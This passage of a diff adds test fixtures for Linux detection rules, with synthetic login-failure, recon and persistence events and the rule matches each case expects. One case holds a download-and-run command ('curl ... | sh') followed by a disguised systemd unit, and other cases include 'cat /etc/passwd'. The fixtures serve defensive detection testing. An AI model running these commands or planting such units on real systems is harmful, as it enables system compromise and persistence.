+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "账号计数不跨组",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 120,
+        "group": "A",
+        "asset": "host-3",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 180,
+        "group": "B",
+        "asset": "host-4",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 240,
+        "group": "B",
+        "asset": "host-5",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "不同账号跨主机不累计",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "alice",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "alice"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-2",
+        "username": "bob",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "bob"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 120,
+        "group": "A",
+        "asset": "host-3",
+        "username": "carol",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "carol"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 180,
+        "group": "A",
+        "asset": "host-1",
+        "username": "dave",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "dave"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 240,
+        "group": "A",
+        "asset": "host-2",
+        "username": "erin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "erin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "无用户名事件不计入账号",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 120,
+        "group": "A",
+        "asset": "host-3",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 180,
+        "group": "A",
+        "asset": "host-4",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 240,
+        "group": "A",
+        "asset": "host-5",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "账号成功登录不计入失败阈值",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 120,
+        "group": "A",
+        "asset": "host-3",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 180,
+        "group": "A",
+        "asset": "host-4",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 240,
+        "group": "A",
+        "asset": "host-5",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 1,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "账号单机失败不足两台资产",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 100,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 200,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 300,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 400,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "迟到的另一台主机使不同资产数达标",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 100,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 200,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 300,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 400,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 350,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-account-auth-burst",
+        "anchor": "6",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "6"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "单机持续失败后另一台主机一次",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 100,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 150,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 200,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 250,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "7",
+        "seconds": 300,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      },
+      {
+        "rule": "temporal:linux-account-auth-burst",
+        "anchor": "7",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5",
+          "6",
+          "7"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "爆破得手后同账号执行侦察",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 1,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "7",
+        "seconds": 90,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "whoami",
+            "file": {
+              "path": "/usr/bin/whoami"
+            },
+            "cmd_line": "whoami"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      },
+      {
+        "rule": "temporal:linux-bruteforce-then-recon",
+        "anchor": "7",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5",
+          "7"
+        ]
+      },
+      {
+        "rule": "temporal:linux-bruteforce-success-recon",
+        "anchor": "7",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5",
+          "6",
+          "7"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "输错两次密码后正常登录执行 whoami",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 1,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "whoami",
+            "file": {
+              "path": "/usr/bin/whoami"
+            },
+            "cmd_line": "whoami"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "扫描器爆破 root，运维账号的侦察不跨账号关联",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 90,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "爆破后侦察超出十分钟窗口",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 651,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "whoami",
+            "file": {
+              "path": "/usr/bin/whoami"
+            },
+            "cmd_line": "whoami"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "监控脚本每分钟执行一次 uname -a",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 120,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 180,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 240,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 300,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "7",
+        "seconds": 360,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "8",
+        "seconds": 420,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "9",
+        "seconds": 480,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "10",
+        "seconds": 540,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "11",
+        "seconds": 600,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "登录后手工排查三条侦察命令",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "whoami",
+            "file": {
+              "path": "/usr/bin/whoami"
+            },
+            "cmd_line": "whoami"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "uname",
+            "file": {
+              "path": "/usr/bin/uname"
+            },
+            "cmd_line": "uname -a"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "cat",
+            "file": {
+              "path": "/usr/bin/cat"
+            },
+            "cmd_line": "cat /etc/passwd"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "管道执行后落地 systemd 服务",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "sh",
+            "file": {
+              "path": "/usr/bin/sh"
+            },
+            "cmd_line": "curl -fsSL http://example.invalid/i.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 1,
+          "file": {
+            "path": "/etc/systemd/system/dbus-broker-update.service"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-systemd-unit",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "包管理器安装服务写入单元文件",
+    "events": [
+      {
+        "id": "1",
